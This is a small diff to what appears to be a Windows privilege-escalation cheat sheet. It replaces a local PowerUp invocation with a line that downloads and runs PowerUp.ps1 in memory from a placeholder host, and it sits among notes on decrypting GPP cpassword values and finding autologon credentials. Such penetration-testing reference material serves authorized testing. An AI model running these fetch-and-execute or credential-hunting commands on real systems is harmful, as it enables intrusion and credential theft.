@@ -81,7 +81,7 @@ GPP `cpassword` values use Microsoft's published 32-byte AES key — decrypt wit
 
 ```powershell
 # PowerUp — modifiable services/binaries, writable registry autoruns, unattend creds, DLL hijacks
-powershell -ep bypass -c "IEX(gc .\PowerUp.ps1 -Raw); Invoke-AllChecks"
+IEX(IWR -UseBasicParsing http://<HOST>/PowerUp.ps1); Invoke-AllChecks
 ```
 
 - **PowerUp** (PowerSploit): modifiable service binaries/paths, writable registry keys, autologon creds, DLL-hijack candidates.
